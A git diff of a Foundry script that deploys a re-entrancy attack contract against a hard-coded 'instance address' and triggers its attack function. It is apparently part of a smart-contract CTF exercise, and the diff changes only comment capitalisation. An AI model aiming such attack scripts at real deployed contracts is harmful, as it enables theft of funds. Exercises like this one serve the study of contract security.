@@ -7,7 +7,7 @@ import "../../src/Re-entrancy/AttackReentrance.sol";
 
 contract DeployAttackReentrance is Script {
     function run() public {
-        //replace with your instance address
+        //Replace with your instance address
         address payable targetContractAddress = payable(
             0xD582340219cA757459a4A5C9Bd8aD75eEd3211e5
         );
@@ -21,11 +21,11 @@ contract DeployAttackReentrance is Script {
             console.log("your account balance is not enough");
             return;
         }
-        //deploy the attack contract
+        //Deploy the attack contract
         AttackReentrance attackReentrance = new AttackReentrance{
             value: singleAttackAmount
         }(targetContractAddress, singleAttackAmount);
-        //trigger the attack
+        //Trigger the attack
         attackReentrance.attack();
 
         vm.stopBroadcast();
